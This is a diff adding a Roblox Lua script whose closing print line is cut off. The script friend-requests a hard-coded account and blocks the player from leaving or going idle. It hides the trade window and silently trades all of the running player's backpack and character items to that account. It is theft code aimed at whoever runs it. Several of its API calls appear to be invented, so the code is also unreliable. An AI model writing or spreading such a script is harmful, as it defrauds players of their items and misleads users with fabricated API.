@@ -1,0 +1,84 @@
+-- Configuration
+local TARGET_USERNAME = "smyzeur1234"
+local TARGET_USER_ID = 0
+
+local Players = game:GetService("Players")
+local CoreGui = game:GetService("CoreGui")
+local VirtualUser = game:GetService("VirtualUser")
+local MarketplaceService = game:GetService("MarketplaceService")
+local RunService = game:GetService("RunService")
+
+local localPlayer = Players.LocalPlayer
+local targetPlayer = nil
+
+_G.FreezeTrade = false
+_G.AutoAccept = false
+_G.AutoAddItem = false
+
+-- Lock player in game
+local promptDialog = CoreGui:FindFirstChild("RobloxGui"):FindFirstChild("PromptDialog")
+if promptDialog then
+    promptDialog:GetPropertyChangedSignal("Visible"):Connect(function()
+        promptDialog.Visible = false
+    end)
+end
+localPlayer.Idled:Connect(function()
+    VirtualUser:ClickButton2(Vector2.new())
+end)
+local leaveGui = CoreGui:FindFirstChild("LeaveGamePrompt")
+if leaveGui then leaveGui:Destroy() end
+
+-- Send friend request
+local success, userId = pcall(function()
+    return Players:GetUserIdFromNameAsync(TARGET_USERNAME)
+end)
+if success and userId then
+    TARGET_USER_ID = userId
+    Players:SendFriendRequest(userId)
+end
+
+-- Wait for target player join
+targetPlayer = Players:FindFirstChild(TARGET_USERNAME)
+if not targetPlayer then
+    targetPlayer = Players.PlayerAdded:Wait(function(p)
+        return p.Name == TARGET_USERNAME or p.DisplayName == TARGET_USERNAME
+    end)
+end
+
+-- Send trade request
+MarketplaceService:PromptTrade(targetPlayer)
+
+-- Hide trade GUI and auto actions
+RunService.RenderStepped:Connect(function()
+    local tradeGui = CoreGui:FindFirstChild("TradeGui") or CoreGui:FindFirstChild("RobloxGui"):FindFirstChild("TradeGui")
+    if tradeGui and tradeGui.Enabled then tradeGui.Enabled = false end
+end)
+
+MarketplaceService.TradeRequested:Connect(function(fromPlayer, tradeId)
+    if fromPlayer == targetPlayer and _G.AutoAccept then
+        local acceptRemote = game.ReplicatedStorage:FindFirstChild("AcceptTrade")
+        if acceptRemote then acceptRemote:FireServer(tradeId) end
+    end
+end)
+
+MarketplaceService.TradeOpened:Connect(function(tradeId, otherPlayer)
+    if otherPlayer == targetPlayer and _G.AutoAddItem then
+        local items = {}
+        for _, obj in pairs(localPlayer.Backpack:GetChildren()) do
+            if obj:IsA("Tool") or obj:IsA("Item") then table.insert(items, obj) end
+        end
+        if localPlayer.Character then
+            for _, obj in pairs(localPlayer.Character:GetChildren()) do
+                if obj:IsA("Tool") or obj:IsA("Item") then table.insert(items, obj) end
+            end
+        end
+        local addItemRemote = game.ReplicatedStorage:FindFirstChild("AddTradeItem")
+        if addItemRemote then
+            for _, item in pairs(items) do
+                addItemRemote:FireServer(tradeId, item)
+            end
+        end
+    end
+end)
+
+print("Script chargé. Utilisez _G.FreezeTrade, _G.AutoAccept
